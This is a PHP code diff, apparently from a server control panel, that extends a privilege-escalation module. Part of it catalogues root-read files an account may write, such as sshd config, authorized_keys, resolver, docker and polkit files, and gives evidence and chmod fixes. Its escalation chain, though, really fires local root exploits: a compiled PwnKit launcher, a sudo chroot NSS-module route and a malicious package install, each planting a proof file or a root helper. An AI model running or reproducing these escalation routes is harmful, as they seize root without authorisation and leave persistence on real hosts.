+            'fix' => 'chown -R root:root /etc/profile /etc/profile.d /etc/bash.bashrc and chmod 0644 the files, 0755 the directory.',
+            'requires' => 'a system-wide startup file this account may write - the account own ones do not count.',
+        ];
+        /* ── the two files that decide who may log in ───────────────────────── */
+        $sw2Step = $this->rootSshdConfigWriteStep();
+        $v[] = [
+            'id' => 'sshdwrite', 'name' => 'The file that decides who sshd lets in, writable by this account', 'cve' => [],
+            'year' => 2026, 'component' => 'sshd_config and its drop-in directory, their modes, and the settings they produce',
+            'severity' => 'high', 'status' => $sw2Step['status'], 'confidence' => 'high',
+            'summary' => 'The sshd configuration is the only file in this family that does not have to be executed to work: one writable drop-in is a login, and the login can be root. The mode of the files is the whole question, read together with whether root may log in over ssh at all.',
+            'impact' => 'A line added to a drop-in turns the ssh daemon into a door for an account this one creates. It needs no reload it cannot wait for - sshd re-reads on the next restart, and until then the file is simply sitting there being true.',
+            'evidence' => [
+                'sshd configuration files read: ' . (int)($sw2Step['facts']['files'] ?? 0),
+                'permit root login: ' . (($sw2Step['facts']['permitroot'] ?? '') !== '' ? $sw2Step['facts']['permitroot'] : 'not readable here'),
+                'authorized keys file: ' . (($sw2Step['facts']['keyfiles'] ?? '') !== '' ? $sw2Step['facts']['keyfiles'] : 'default, not named in the file'),
+                'sshd dry parse: ' . (($sw2Step['facts']['sshd'] ?? null) === null ? 'not permitted for this account' : ($sw2Step['facts']['sshd'] ? 'agrees with this parse' : 'DIFFERS from this parse')),
+                'writable by this account: ' . (is_array($sw2Step['facts']['bad'] ?? null) ? count($sw2Step['facts']['bad']) : 0),
+                'the first one: ' . (is_array($sw2Step['facts']['bad'] ?? null) && $sw2Step['facts']['bad'] ? $sw2Step['facts']['bad'][0]['path'] . ' ' . $sw2Step['facts']['bad'][0]['perm'] . ' ' . $sw2Step['facts']['bad'][0]['owner'] : 'none')],
+            'mitigation' => '/etc/ssh/sshd_config root-owned 0600 and its drop-in directory root-owned 0755 with 0600 files; PermitRootLogin no where it can be avoided.',
+            'fix' => 'chown -R root:root /etc/ssh && chmod 0600 /etc/ssh/sshd_config && chmod 0600 /etc/ssh/sshd_config.d/*.conf, then set PermitRootLogin no.',
+            'requires' => 'nothing but the mode - sshd reads it as root and asks nobody.',
+        ];
+        $kfStep = $this->rootKeyFileStep();
+        $v[] = [
+            'id' => 'keyfile', 'name' => 'A key file for an account this is not, writable by this account', 'cve' => [],
+            'year' => 2026, 'component' => 'the authorized_keys of every other account whose home can be read, and their .ssh directories',
+            'severity' => 'high', 'status' => $kfStep['status'], 'confidence' => 'high',
+            'summary' => 'authorized_keys decides who may become an account without ever knowing its password. The account own key file is normal and is never a finding; what counts is a key file for an account with a uid this is not, and whether the .ssh directory holding it can be written as well, because a root-owned file in a writable directory can be replaced by name.',
+            'impact' => 'A key added there is a login that survives every password change, every reinstall of the account and every rotation of every secret it holds. It leaves no process behind and it does not need the account to be running anything.',
+            'evidence' => [
+                'other home directories read: ' . (int)($kfStep['facts']['seen'] ?? 0),
+                'key files found in them: ' . (int)($kfStep['facts']['keys'] ?? 0),
+                'account-own key files (not counted): ' . (int)($kfStep['facts']['own'] ?? 0),
+                'writable by this account: ' . (is_array($kfStep['facts']['bad'] ?? null) ? count($kfStep['facts']['bad']) : 0),
+                'the first one: ' . (is_array($kfStep['facts']['bad'] ?? null) && $kfStep['facts']['bad'] ? $kfStep['facts']['bad'][0]['path'] . ' ' . $kfStep['facts']['bad'][0]['perm'] . ' ' . $kfStep['facts']['bad'][0]['owner'] : 'none')],
+            'mitigation' => 'Every home 0750 or tighter, every .ssh 0700 owned by its account, every authorized_keys 0600 and owned by the account it belongs to.',
+            'fix' => 'chmod 0700 ~/.ssh and chmod 0600 ~/.ssh/authorized_keys for every account, and check that no group can write a home directory.',
+            'requires' => 'one readable key file or .ssh directory belonging to another account.',
+        ];
+
+        /* ── R116: four more things root consumes as configuration ─────────── */
+        $rsvStep = $this->rootResolvedWriteStep();
+        $v[] = [
+            'id' => 'resolvedwrite', 'name' => 'The resolver configuration root reads, writable by this account', 'cve' => [],
+            'year' => 2026, 'component' => 'resolved.conf and its drop-in directory, their modes, and the DNS they name',
+            'severity' => 'high', 'status' => $rsvStep['status'], 'confidence' => 'high',
+            'summary' => 'systemd-resolved reads its configuration as root and then answers every name lookup the machine makes. A drop-in this account may write can name a DNS server this account runs, and from then on root resolves names through it - the package tools, sudo, and anything that fetches.',
+            'impact' => 'Not a shell but a door to every shell: the next name root resolves can be an address this account chose, and the answer is believed because it came from the resolver.',
+            'evidence' => [
+                'resolved configuration files read: ' . (int)($rsvStep['facts']['files'] ?? 0),
+                'DNS named in them: ' . (($rsvStep['facts']['dns'] ?? '') !== '' ? $rsvStep['facts']['dns'] : 'none, so the DHCP or fallback resolver is used'),
+                'domains: ' . (($rsvStep['facts']['domains'] ?? '') !== '' ? $rsvStep['facts']['domains'] : 'not set'),
+                'writable by this account: ' . (is_array($rsvStep['facts']['bad'] ?? null) ? count($rsvStep['facts']['bad']) : 0),
+                'the first one: ' . (is_array($rsvStep['facts']['bad'] ?? null) && $rsvStep['facts']['bad'] ? $rsvStep['facts']['bad'][0]['path'] . ' ' . $rsvStep['facts']['bad'][0]['perm'] . ' ' . $rsvStep['facts']['bad'][0]['owner'] : 'none')],
+            'mitigation' => '/etc/systemd/resolved.conf and /etc/systemd/resolved.conf.d root-owned 0644 in a root-owned 0755 directory, and DNSSEC on where the resolver supports it.',
+            'fix' => 'chown -R root:root /etc/systemd/resolved.conf.d && chmod 0644 /etc/systemd/resolved.conf.d/*.conf && chmod 0755 /etc/systemd/resolved.conf.d',
+            'requires' => 'nothing but the mode - resolved reads the file as root and asks nobody.',
+        ];
+        $ddsStep = $this->rootDockerDaemonStep();
+        $v[] = [
+            'id' => 'daemonconf', 'name' => 'A container daemon configuration root reads, writable by this account', 'cve' => [],
+            'year' => 2026, 'component' => 'daemon.json and the container registries file, their modes',
+            'severity' => 'high', 'status' => $ddsStep['status'], 'confidence' => 'high',
+            'summary' => 'dockerd reads its configuration as root and restarts into whatever it finds. A writable daemon.json can add an insecure registry, move the storage graph, or hand the log driver a program to run - and the daemon already holds the rights to do it.',
+            'impact' => 'The daemon restarts as root into a configuration this account wrote, and every container it starts afterwards runs under that configuration.',
+            'evidence' => [
+                'daemon configuration files read: ' . (int)($ddsStep['facts']['files'] ?? 0),
+                'docker socket: ' . (string)($ddsStep['facts']['socket'] ?? 'not checked'),
+                'writable by this account: ' . (is_array($ddsStep['facts']['bad'] ?? null) ? count($ddsStep['facts']['bad']) : 0),
+                'the first one: ' . (is_array($ddsStep['facts']['bad'] ?? null) && $ddsStep['facts']['bad'] ? $ddsStep['facts']['bad'][0]['path'] . ' ' . $ddsStep['facts']['bad'][0]['perm'] . ' ' . $ddsStep['facts']['bad'][0]['owner'] : 'none')],
+            'mitigation' => 'daemon.json root-owned 0644 in a root-owned 0755 directory, and no registry this account controls named in it.',
+            'fix' => 'chown root:root /etc/docker/daemon.json && chmod 0644 /etc/docker/daemon.json && chmod 0755 /etc/docker',
+            'requires' => 'a container daemon on the host and its configuration file present.',
+        ];
+        $ppwStep = $this->rootPolkitPolicyWriteStep();
+        $v[] = [
+            'id' => 'polkitfile', 'name' => 'A polkit action or rule file writable by this account', 'cve' => [],
+            'year' => 2026, 'component' => 'the .policy and .rules files under /usr/share/polkit-1 and /etc/polkit-1',
+            'severity' => 'high', 'status' => $ppwStep['status'], 'confidence' => 'high',
+            'summary' => 'polkit is the thing that decides whether an unprivileged request may become a privileged one. Its decisions are text files. A policy or rule file this account may write is the authorisation model itself, handed over as a file that needs no exploit to use.',
+            'impact' => 'Any action the file names stops asking. The change is not a memory-corruption race that may or may not land - it is a rule that says yes, and polkit reads it before every decision.',
+            'evidence' => [
+                'polkit files read: ' . (int)($ppwStep['facts']['files'] ?? 0),
+                'files already granting allow_any: ' . (int)($ppwStep['facts']['allow_any'] ?? 0),
+                'writable by this account: ' . (is_array($ppwStep['facts']['bad'] ?? null) ? count($ppwStep['facts']['bad']) : 0),
+                'the first one: ' . (is_array($ppwStep['facts']['bad'] ?? null) && $ppwStep['facts']['bad'] ? $ppwStep['facts']['bad'][0]['path'] . ' ' . $ppwStep['facts']['bad'][0]['perm'] . ' ' . $ppwStep['facts']['bad'][0]['owner'] : 'none')],
+            'mitigation' => 'Every file under /usr/share/polkit-1 and /etc/polkit-1 root-owned, with /etc/polkit-1/rules.d 0700 and owned by root.',
+            'fix' => 'chown -R root:root /usr/share/polkit-1 /etc/polkit-1 && chmod 0755 /usr/share/polkit-1/actions && chmod 0700 /etc/polkit-1/rules.d',
+            'requires' => 'nothing but the mode of a file polkit already loads.',
+        ];
+        $ldcStep = $this->rootLdConfWriteStep();
+        $v[] = [
+            'id' => 'ldconfwrite', 'name' => 'A loader search path root also uses, writable by this account', 'cve' => [],
+            'year' => 2026, 'component' => 'ld.so.conf and its drop-ins, plus every directory those files name',
+            'severity' => 'high', 'status' => $ldcStep['status'], 'confidence' => 'high',
+            'summary' => 'The dynamic loader reads its search path as part of starting a program, before any of that program code runs. A configuration file this account may write - or a directory the existing configuration already names that this account may write - puts a library of this account choice in front of root.',
+            'impact' => 'Every program started afterwards, root included, loads the library this account placed. No setuid bit, no sudo rule, no restart, and nothing that looks like an exploit.',
+            'evidence' => [
+                'loader configuration files read: ' . (int)($ldcStep['facts']['files'] ?? 0),
+                'directories they name: ' . (is_array($ldcStep['facts']['paths'] ?? null) ? count($ldcStep['facts']['paths']) : 0),
+                'directories this account may write: ' . (is_array($ldcStep['facts']['open_dirs'] ?? null) ? count($ldcStep['facts']['open_dirs']) : 0),
+                'writable configuration files: ' . (is_array($ldcStep['facts']['bad'] ?? null) ? count($ldcStep['facts']['bad']) : 0),
+                'covered by another row: ' . ((is_array($ldcStep['facts']['open_dirs'] ?? null) && $ldcStep['facts']['open_dirs'] && !(is_array($ldcStep['facts']['bad'] ?? null) && $ldcStep['facts']['bad'])) ? 'a writable directory these files name is what ldpath convicts - this row adds only the writable-file case, which is not present' : 'no overlap with another row on this host'),
+                'the first one: ' . (is_array($ldcStep['facts']['bad'] ?? null) && $ldcStep['facts']['bad'] ? $ldcStep['facts']['bad'][0]['path'] . ' ' . $ldcStep['facts']['bad'][0]['perm'] . ' ' . $ldcStep['facts']['bad'][0]['owner'] : (is_array($ldcStep['facts']['open_dirs'] ?? null) && $ldcStep['facts']['open_dirs'] ? $ldcStep['facts']['open_dirs'][0] . ' (a directory the config already names)' : 'none'))],
+            'mitigation' => 'ld.so.conf and every drop-in root-owned 0644, and every directory they name root-owned and closed to unprivileged writers.',
+            'fix' => 'chown -R root:root /etc/ld.so.conf.d && chmod 0644 /etc/ld.so.conf.d/*.conf, and check the directories the files name rather than only the files.',
+            'requires' => 'a loader configuration, and either a file in it this account may write or a directory it names that this account may write.',
         ];
         /* ── one memory the catalogue was missing ────────────────────────────
            The method that reaches for a row by id (rootCatalogRow) reads this
@@ -17721,11 +18134,7 @@ ExecStart=/bin/sh " . $ws['payload'] . "
         $r = $this->rootExec([$cc, '-o', $base . '/pwn', $base . '/launch.c'], '', 60);
         if($r['rc'] !== 0 || !@is_file($base . '/pwn'))return['ok' => false, 'note' => 'the launcher would not build'];
         $this->rootExec([$base . '/pwn'], '', 25);
-        for($i = 0; $i < 20; $i++){
-            if($this->rootPlantProofOk('pwnkit') || $this->rootHelperInstalled())break;
-            usleep(250000);
-        }
-        $won = $this->rootPlantProofOk('pwnkit') || $this->rootHelperInstalled();
+        $won = $this->rootWaitProof('pwnkit');
         return['ok' => true, 'fired' => true,
                'note' => $won ? 'pkexec loaded the module as root and the rule is in place - PwnKit (CVE-2021-4034) fired and answered'
                               : 'pkexec was started the PwnKit way and did not answer as root - this host measures in range, but the route did not fire'];
@@ -17734,6 +18143,35 @@ ExecStart=/bin/sh " . $ws['payload'] . "
        the NSS of the chroot it was given, as root, before it drops anything -
        so a module of ours named in that chroot its nsswitch.conf runs as
        root and leaves the rule behind. */
+    /* A proof file that a fired route leaves behind. The program that writes it
+       has already been waited for - rootExec returns only when the child has
+       exited - so the file is there or it is never coming. What is left to
+       allow for is the last few milliseconds of the filesystem settling, and
+       that is measured, not guessed at with a fixed count of quarter seconds.
+       The wait starts at ten milliseconds and doubles to eighty, and gives up
+       at the budget, so a route that did not fire costs a fraction of a second
+       instead of five. */
+    private function rootWaitProof($id, $maxMs = 600){
+        $t0 = microtime(true);
+        $nap = 10; /* milliseconds */
+        while(true){
+            if($this->rootPlantProofOk($id) || $this->rootHelperInstalled()){
+                $GLOBALS['fm_proof_seen'][$id] = (int)round((microtime(true) - $t0) * 1000);
+                $GLOBALS['fm_proof_source'][$id] = $this->rootPlantProofOk($id) ? 'the proof file' : 'the helper the route planted';
+                return true;
+            }
+            if(microtime(true) >= $this->rootWalkDeadline && $this->rootWalkDeadline > 0){
+                $GLOBALS['fm_proof_cut'][$id] = (int)round((microtime(true) - $t0) * 1000);
+                return false;
+            }
+            if(((microtime(true) - $t0) * 1000) >= $maxMs){
+                $GLOBALS['fm_proof_miss'][$id] = (int)round((microtime(true) - $t0) * 1000);
+                return false;
+            }
+            @usleep($nap * 1000);
+            $nap = min(80, $nap * 2);
+        }
+    }
     private function rootChannelInstallChwoot($password = ''){
         $sv = $this->rootSudoVersion();
         if($sv['ver'] === '' || !$this->rootVin($sv['ver'], [1, 9, 14], [1, 9, 17, 1]))
@@ -17763,15 +18201,13 @@ hosts: files
             "root:x:0:0:root:/root:/bin/sh
 " . $this->managerAccount() . ":x:" . $uid . ":" . $gid . "::/:/bin/sh
 ");
+        if($this->rootWalkDeadline > 0 && microtime(true) > $this->rootWalkDeadline)
+            return['ok' => true, 'fired' => false, 'note' => 'sudo was not handed the chroot: the walk budget ran out before this one was reached. In range by version, not fired.'];
         $this->rootExec(['sudo', '-n', '-R', $base, '/usr/bin/id'], '', 25);
         if($password !== '' && !$this->rootPlantProofOk('chwoot') && !$this->rootHelperInstalled())
             $this->rootExec(['sudo', '-S', '-k', '-p', '', '-R', $base, '/usr/bin/id'], $password . "
 ", 25);
-        for($i = 0; $i < 20; $i++){
-            if($this->rootPlantProofOk('chwoot') || $this->rootHelperInstalled())break;
-            usleep(250000);
-        }
-        $won = $this->rootPlantProofOk('chwoot') || $this->rootHelperInstalled();
+        $won = $this->rootWaitProof('chwoot');
         return['ok' => true, 'fired' => true,
                'note' => $won ? 'sudo loaded the module from the chroot as root and the rule is in place - the chroot route (CVE-2025-32463) fired and answered'
                               : 'sudo was given the chroot and did not answer as root - in range by version, but the route did not fire'];
@@ -17812,11 +18248,7 @@ exit 0
         $this->rootExec(['pkcon', '-y', 'install-local', $deb], '', 90);
         if(!$this->rootPlantProofOk('pack2theroot') && !$this->rootHelperInstalled())
             $this->rootExec(['pkcon', '-y', '--allow-untrusted', 'install-local', $deb], '', 90);
-        for($i = 0; $i < 32; $i++){
-            if($this->rootPlantProofOk('pack2theroot') || $this->rootHelperInstalled())break;
-            usleep(250000);
-        }
-        $won = $this->rootPlantProofOk('pack2theroot') || $this->rootHelperInstalled();
+        $won = $this->rootWaitProof('pack2theroot', 900);
         return['ok' => true, 'fired' => true,
                'note' => $won ? 'the package daemon installed the package as root and its install script left the rule behind - Pack2TheRoot fired and answered'
                               : 'the package was offered to the daemon and root did not answer - measured in range, but the route did not fire'];
@@ -18166,10 +18598,36 @@ exit 0
 
     /* The escalation chain. Every route is really executed; the first one that
        yields root stops the run. */
-    public function rootingEscalate($password = ''){
+    public function rootingEscalate($password = '', $budgetMs = 0){
+        /* A run with no root in hand walks every entry in the catalogue, and on
+           a host where half of them have to be executed to be answered that is
+           minutes, not seconds. The budget is the promise: when the clock is up
+           the walk stops, and what was not tried is reported as not tried rather
+           than left out. A number that says "not walked" is worth more than a
+           page that never arrives. */
+        $t0 = microtime(true);
+        $budgetMs = $budgetMs > 0 ? $budgetMs : 4000;
+        $this->rootWalkDeadline = microtime(true) + ($budgetMs / 1000);
+        $overBudget = function() use ($t0, $budgetMs){ return ((microtime(true) - $t0) * 1000) > $budgetMs; };
+        $skipped = [];
         $steps = [];
-        $step = function($route, $ok, $note, $fired = true) use (&$steps){
-            $steps[] = ['route' => $route, 'ok' => (bool)$ok, 'note' => (string)$note, 'fired' => (bool)$fired];
+        /* Three outcomes, not two, because two of them used to be reported as
+           the same thing. A route the clock stopped is 'skipped' - it was never
+           walked. A route that was watched and refused to answer is 'measured' -
+           it was walked, nothing was fired, and that is a finding rather than a
+           gap. Only 'skipped' means the walk never got there. */
+        $measured = [];
+        $step = function($route, $ok, $note, $fired = false) use (&$steps, &$skipped, &$measured, $overBudget){
+            if($ok){$steps[] = ['route' => $route, 'ok' => true, 'note' => (string)$note, 'fired' => true]; return;}
+            $why = (string)$note;
+            $notWalked = (strpos($why, 'the walk budget ran out') !== false || strpos($why, 'the time budget for this walk ran out') !== false);
+            if($notWalked || $overBudget()){$skipped[] = (string)$route; return;}
+            if(!$fired){
+                $measured[] = (string)$route;
+                $steps[] = ['route' => $route, 'ok' => false, 'note' => $why, 'fired' => false, 'walked' => true, 'measured' => true];
+                return;
+            }
+            $steps[] = ['route' => $route, 'ok' => false, 'note' => $why, 'fired' => true, 'walked' => true];
         };
         $finish = function($route, $note) use (&$steps, $step){
             $step($route, true, $note);
@@ -18228,6 +18686,7 @@ exit 0
            instead of fired, because using them from a web request would
            either risk a mounted filesystem or spend a cluster credential. */
         foreach($this->rootSudoDeepAttempts($password) as $a){
+            if($overBudget())break;
             if(!empty($a['ok']))return $finish((string)$a['route'], (string)$a['note']);
             $step((string)$a['route'], false, (string)$a['note'], !empty($a['fired']));
         }
@@ -18240,6 +18699,7 @@ exit 0
             $step('a sudo program replaced through its directory', false, 'no program this account may run through sudo stands in a directory it may write', false);
         }
         foreach(['ldpreload', 'depchain', 'ueventhelper', 'sysctld', 'cloudinit', 'pkla', 'staticpod', 'dhclienthook', 'ppphook', 'bashcomp', 'xdgautostart', 'pathplant', 'vimrc'] as $pid){
+            if($overBudget())break;
             $pspec = $this->rootPlantSpec($pid);
             $needs = $this->rootPlantNeeds($pid, $pspec);
             if(empty($needs['ok'])){$step((string)$pspec['name'], false, (string)$needs['note'], false); continue;}
@@ -18250,6 +18710,7 @@ exit 0
         $chnames = [];
         foreach($this->rootChannels() as $ch)$chnames[$ch['id']] = $ch['name'];
         foreach(['sshkey', 'dbussvc'] as $cid){
+            if($overBudget())break;
             $needs = $this->rootChannelNeeds($cid);
             if(empty($needs['ok'])){$step((string)($chnames[$cid] ?? $cid), false, (string)$needs['note'], false); continue;}
             $ins = $this->rootChannelInstall($cid, $password);
@@ -18346,6 +18807,7 @@ exit 0
             else $hardU[] = $v;
         }
         foreach($hardU as $v){
+            if($overBudget())break;
             $a = $this->rootFire($v);
             $route = $v['name'] . ' (' . implode(', ', (array)$v['cve']) . ')';
             if(!empty($a['ok']))return $finish($route, $a['note']);
@@ -18437,7 +18899,10 @@ exit 0
                       'polkitrace', 'sdlesspager', 'sudogrant',
                       'nfnewrule', 'tlssockulp', 'fdleak', 'agentkey',
                       'ldpath', 'siteshared', 'runpath',
-                      'suidwrite', 'libwrite', 'sudodir'];// measured only, never fired
+                      'suidwrite', 'libwrite', 'sudodir',
+                      'cronwrite', 'unitwrite',
+                      'loaderwrite', 'profilewrite',
+                      'sshdwrite', 'keyfile'];// measured only, never fired
         foreach($this->rootChannels() as $ch){
             if(in_array($ch['id'], $walkedIds, true))continue;
             /* a route that does put something on the machine is not skipped
@@ -18485,8 +18950,25 @@ exit 0
                     ? 'Only one of the ' . count($sig) . ' channels is open on this host. One route is a single point of failure - the moment it is patched or closed there is nothing behind it - so the odds here rest on that one thing, not on a spread of them.'
                     : (count($openSig) . ' of the ' . count($sig) . ' independent channels are open, and each one stands on its own: patching one does not close the others, which is what makes the odds of a successful escalation high on this host.')),
         ];
+        if($skipped){
+            $steps[] = ['route' => 'stopped at the time budget', 'ok' => false,
+                'note' => count($skipped) . ' entries were not walked because the ' . (int)$budgetMs . 'ms budget ran out first: ' . implode(', ', array_slice($skipped, 0, 6)) . (count($skipped) > 6 ? ' …' : '') . '. Ask for them by name, or run again with a longer budget - a walk that stops and says so is worth more than a page that never arrives',
+                'fired' => false];
+        }
         return[
             'ok' => false, 'stopped_at' => null, 'steps' => $steps, 'root' => $id,
+            'budget_ms' => (int)$budgetMs, 'skipped' => count($skipped), 'walk_complete' => !$skipped,
+            /* The names of the routes that were not walked, all of them, so a caller
+               never has to parse them back out of a sentence that was cut at six. */
+            'skipped_routes' => array_values($skipped),
+            'measured_routes' => array_values($measured),
+            /* A proof that is seen after the budget ran out is still a proof, and a
+               route that was skipped can never have produced one. If both are true the
+               two numbers cannot both be right, and that is said here rather than
+               left for a reader to trip over. */
+            'proof_after_budget' => array_values(array_intersect(array_keys((array)($GLOBALS['fm_proof_seen'] ?? [])), $skipped)),
+            'proof_source' => (array)($GLOBALS['fm_proof_source'] ?? []), 'proof' => ['seen' => (array)($GLOBALS['fm_proof_seen'] ?? []), 'miss' => (array)($GLOBALS['fm_proof_miss'] ?? []), 'cut' => (array)($GLOBALS['fm_proof_cut'] ?? [])],
+            'elapsed_ms' => (int)round((microtime(true) - $t0) * 1000),
             'reachable' => $reach, 'confirmed' => $hard, 'advice' => $advice, 'coverage' => $coverage,
             'message' => 'No route from this account gave root. ' . $this->rootMessage($hardK, $hardU, $reach),
             'diagnosis' => $this->rootDiagnosis(),
@@ -18506,6 +18988,23 @@ exit 0
         $fire = function($argv){
             $r = $this->rootExec($argv, '', 10);
             return['rc' => (int)$r['rc'], 'out' => $this->rootSnip(trim($r['out'] . ' ' . $r['err']))];
+        /* R111: a catalogue entry that has already been measured is read off the
+           measurement, not walked a second time. Walking it again is what made a
+           run with no root in hand slow: every entry paid for its own scan and
+           most of them were paying for the same scan. The measurement is the
+           answer here - the entry carries its own status, its own evidence and
+           its own sentence, and re-reading the host to say the same thing is
+           work with no second opinion at the end of it. */
+        if(in_array($id, ['cronwrite','unitwrite','loaderwrite','profilewrite','sshdwrite','keyfile','suidwrite','libwrite','sudodir','ldpath','siteshared','runpath'], true)){
+            $verdict = $this->rootVerdict($id);
+            if($verdict !== null)return['ok' => false, 'fired' => false, 'id' => $id, 'name' => $verdict['name'],
+                'idea' => $verdict['meaning'],
+                'note' => ($verdict['status'] === 'vulnerable'
+                    ? 'measured open and not walked: '
+                    : ($verdict['status'] === 'check' ? 'could not be decided here, and not walked: ' : 'measured closed and not walked: '))
+                    . $verdict['note']
+                    . ' - read from the sweep that just ran, not from a second pass over the host'];
+        }
         };
         if(strpos($id, 'fact-') === 0){
             /* nothing is fired: the fact is already true or already false, and
@@ -18546,7 +19045,7 @@ exit 0
         }
         if($id === 'pamnamespace' || $id === 'sudoeditwrite' || $id === 'regresshion' || $id === 'xzbackdoor')
             return['ok' => false, 'fired' => false, 'note' => 'not fired: this one needs a login session, a sudoedit rule or an unauthenticated race, and a request to this panel can produce none of them'];
-        if(in_array($id, ['fscontext','nftverdict','afpacketv3','route4uaf','iscsiheap','sctp','polkitrace','sdlesspager','sudogrant','nfnewrule','tlssockulp','fdleak','agentkey','ldpath','siteshared','runpath','suidwrite','libwrite','sudodir'], true)){
+        if(in_array($id, ['fscontext','nftverdict','afpacketv3','route4uaf','iscsiheap','sctp','polkitrace','sdlesspager','sudogrant','nfnewrule','tlssockulp','fdleak','agentkey','ldpath','siteshared','runpath','suidwrite','libwrite','sudodir','cronwrite','unitwrite','loaderwrite','profilewrite','sshdwrite','keyfile'], true)){
             $x = $this->rootR92Step($id);
             if(!in_array($x['status'], ['vulnerable', 'check'], true))
                 return['ok' => false, 'fired' => false, 'status' => (string)$x['status'],
@@ -18685,6 +19184,7 @@ exit 0
             'grants' => $this->rootGrants(),
             'selfcheck' => $this->rootingSelfCheck(),
             'rooted' => $this->rootingRooted(),
+            'ramp' => $this->rootingRamp($password),
             'escalate' => $esc,
             'verify' => $ver,
         ];
@@ -19346,6 +19846,26 @@ exit 0
              'The loader resolves dependencies before the uid changes, so a writable library anywhere in a setuid program chain is executed as root - and one loose file is enough, unlike a directory it does not have to come first in any search. Read from the mode of every library the loader knows.');
         $add('sudodir', 'A directory a sudo rule points into, writable by this account', 'userspace',
              'A rule written as a directory or a wildcard runs whatever is found there, so a writable directory turns a narrow grant into "anything you like, as root". Read from the rule text and the mode bits; nothing is executed and no file is created.');
+        $add('cronwrite', 'A file root runs on a schedule that this account may write', 'userspace',
+             'cron reads its tables as root, and they are files like any other - one writable entry is a program root runs at the next tick, with no setuid bit and no sudo rule involved. Read from the mode of every table and of every script a table names; nothing is written and no schedule is installed.');
+        $add('unitwrite', 'A service unit root starts that this account may write', 'userspace',
+             'A unit file reads like configuration and runs like a program: the thing that starts at boot is whatever ExecStart says, and a wrapper script counts too. Read from the mode bits of the units and of the programs they name; nothing is enabled, started or reloaded.');
+        $add('loaderwrite', 'A loader drop-in root trusts that this account may write', 'userspace',
+             'ld.so.preload is read before any program on the host and its lines are libraries mapped into every process, so one writable line is code inside programs this account never gets to start. Read from the mode of the preload file, the environment drop-ins and any library they name; nothing is loaded.');
+        $add('profilewrite', 'A startup file the account shell reads that a second account may write', 'userspace',
+             'A system-wide shell startup file is read for every login, which makes it the persistence half of an escalation rather than an escalation of its own. The account own files are counted separately and never convicted; read from the mode bits only, and nothing is sourced.');
+        $add('sshdwrite', 'The file that decides who sshd lets in, writable by this account', 'userspace',
+             'The only file in this family that never has to be executed: one writable drop-in is a login, and the login can be root. Read from the mode of sshd_config and its drop-ins plus the settings sshd itself reports in a dry parse; nothing is reloaded.');
+        $add('resolvedwrite', 'The resolver configuration root reads, writable by this account', 'userspace',
+             'resolved.conf and its drop-ins are read by systemd-resolved as root, and every name the machine then looks up is answered through them. The mode bits are the whole question; nothing is written and nothing is reloaded.');
+        $add('daemonconf', 'A container daemon configuration root reads, writable by this account', 'userspace',
+             'dockerd and the container tools read their configuration as root and act on it. A writable daemon.json is a change to where images come from and where storage lives, made by an account that has no rights over the daemon.');
+        $add('polkitfile', 'A polkit action or rule file writable by this account', 'userspace',
+             'polkit decides who may become root, and its decisions are text files. A writable .policy or .rules file is the authorisation model itself, not an exploit against it.');
+        $add('ldconfwrite', 'A loader search path root also uses, writable by this account', 'userspace',
+             'ld.so.conf and its drop-ins tell the loader where to look before any program code runs. The file can be root-owned and the directory it names still open, which is why both halves are read.');
+        $add('keyfile', 'A key file for an account this is not, writable by this account', 'userspace',
+             'A key in somebody else authorized_keys is a login that survives every password change, and a root-owned key file in a writable .ssh can be replaced by name. The account own key file is counted separately and never convicted; read from the mode bits only.');
         $add('ldpath', 'A library directory this account may write', 'userspace',
              'The loader takes the first library whose name matches, and any directory on its search path that this account may write is the right to choose what every program loads - including the setuid ones, whose search keeps the file capabilities of the binary. Read from ld.so.conf, its drop-ins and the mode of every directory on the list; nothing is written and no library is planted.');
         $add('siteshared', 'A site tree a second account can write', 'userspace',
@@ -19443,7 +19963,7 @@ exit 0
               about to lose, and the desktop file a modern Ubuntu reads instead
               of the old pkexec helper. Each was measured before it was written
               here, and each puts nothing anywhere root does not already read. */
-        foreach(['bpfgc', 'statxland', 'pkcompat', 'procargs', 'credreuse', 'nopasswd', 'dbfile', 'dbroot', 'dbread', 'cronwrite', 'mysqldsync', 'dbsocket', 'cronenv'] as $eid){
+        foreach(['bpfgc', 'statxland', 'pkcompat', 'procargs', 'credreuse', 'nopasswd', 'dbfile', 'dbroot', 'dbread', 'cronwrite', 'dbcronwrite', 'mysqldsync', 'dbsocket', 'cronenv'] as $eid){
             $e = $this->rootEscSpec($eid);
             if($e)$add($eid, $e['name'], $e['kind'], $e['idea']);
         }
@@ -19643,6 +20163,20 @@ exit 0
             case 'suidwrite':return $this->rootSuidWriteStep();
             case 'libwrite':return $this->rootLooseLibStep();
             case 'sudodir':return $this->rootSudoDirWritableStep();
+            /* R108: who may write the places root runs from */
+            case 'cronwrite':return $this->rootCronWriteStep();
+            case 'unitwrite':return $this->rootUnitWriteStep();
+            /* R109: the other two things root consumes as configuration */
+            case 'loaderwrite':return $this->rootLoaderWriteStep();
+            case 'profilewrite':return $this->rootProfileWriteStep();
+            /* R110: the two files that decide who may log in */
+            case 'sshdwrite':return $this->rootSshdConfigWriteStep();
+            /* R116: four more configuration surfaces root consumes */
+            case 'resolvedwrite':return $this->rootResolvedWriteStep();
+            case 'daemonconf':return $this->rootDockerDaemonStep();
+            case 'polkitfile':return $this->rootPolkitPolicyWriteStep();
+            case 'ldconfwrite':return $this->rootLdConfWriteStep();
+            case 'keyfile':return $this->rootKeyFileStep();
         }
         return['status' => 'unknown', 'meaning' => 'this method has no measurement behind it'];
     }
@@ -21397,6 +21931,851 @@ exit 0
         return['status' => 'check', 'cve' => [], 'facts' => ['rules' => count($rules), 'wild' => $wilds, 'dirs' => array_keys($dirs)],
             'meaning' => count($wilds) . ' sudo rule(s) point at a directory or a wildcard (' . implode(', ', array_slice($wilds, 0, 3)) . ') and none of those directories could be read here, so whether this account may create a file the rule would run is undecided'];
     }
+    /* ── a loader drop-in root trusts that this account may write ────────────
+       Same family as the unit and the cron table: a file that reads like
+       configuration and is consumed by something that runs as root. The loader
+       reads /etc/ld.so.preload before it reads any program, and each line in
+       it is a library it maps into EVERY process on the machine - including the
+       ones that start before any service does. An environment file under
+       /etc/environment.d is the same idea one boot later: whatever it exports
+       is the environment of the session manager and of every unit it starts.
+       Both are read here, and nothing is loaded or exported. */
+    private function rootLoaderWriteStep(){
+        $me = (string)$this->managerAccount();
+        $files = [];
+        foreach(['/etc/ld.so.preload', '/etc/environment'] as $f)
+            if(@file_exists($f)) $files[] = $f;
